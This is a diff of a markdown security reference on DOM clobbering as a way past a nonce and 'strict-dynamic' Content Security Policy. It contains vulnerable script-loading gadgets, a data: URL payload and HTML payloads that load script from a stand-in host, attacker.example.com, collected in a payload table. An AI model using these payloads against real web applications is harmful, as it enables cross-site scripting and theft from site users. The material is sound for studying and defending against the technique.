@@ -13,18 +13,23 @@ No `<script>` injection, no nonce, no `unsafe-inline`, no `unsafe-eval` — only
 ## Indicators of Vulnerability
 
 - CSP `script-src` has `strict-dynamic` with `nonce-`:
+
   ```
   Content-Security-Policy: script-src 'nonce-abc123' 'strict-dynamic'
   ```
+
 - App allows arbitrary HTML but blocks `<script>` directly
 - Nonced script reads DOM-accessible property to build script URL:
+
   ```javascript
   var ehy = window.ehy || {};
   var script = document.createElement('script');
   script.src = ehy.codeBasePath + '/utils.js';  // clobberable sink
   document.body.appendChild(script);
   ```
+
 - Common clobberable gadget patterns:
+
   ```javascript
   script.src = obj.path + '/file.js'
   document.createElement('script').src = window.config.url
@@ -66,6 +71,7 @@ Two elements with same `id` → `HTMLCollection`; `name` on second element acces
 ```html
 <a id=x><a id=x name=y href="VALUE">
 ```
+
 - `window.x` → `HTMLCollection`
 - `window.x.y` → href of second anchor → `"VALUE"`
 
@@ -78,9 +84,11 @@ Two elements with same `id` → `HTMLCollection`; `name` on second element acces
 ```
 
 Resolves:
+
 ```
 script.src = "data:,alert(1)//" + "/utils.js" = "data:,alert(1)///utils.js"
 ```
+
 `///utils.js` treated as comment in `data:` context.
 
 **HTTP URL variant** (more reliable):
@@ -90,10 +98,12 @@ script.src = "data:,alert(1)//" + "/utils.js" = "data:,alert(1)///utils.js"
 ```
 
 Resolves:
+
 ```
 script.src = "//attacker.example.com/xss/xss.js?" + "/utils.js"
            = "//attacker.example.com/xss/xss.js?/utils.js"
 ```
+
 `?` moves appended `/utils.js` into query string — exploit URL valid.
 
 ### Why CSP Trusts Injected Script
@@ -108,7 +118,7 @@ script.src = "//attacker.example.com/xss/xss.js?" + "/utils.js"
 ## Payload Table
 
 | Depth | Property | Payload |
-|-------|----------|---------|
+| ------- | ---------- | --------- |
 | 1-level | `window.x` | `<a id=x href="//attacker.example.com/xss.js?">` |
 | 2-level | `window.x.y` | `<a id=x><a id=x name=y href="//attacker.example.com/xss.js?">` |
 | 2-level (form) | `window.x.y` | `<form id=x><output name=y>//attacker.example.com/xss.js?</output></form>` |
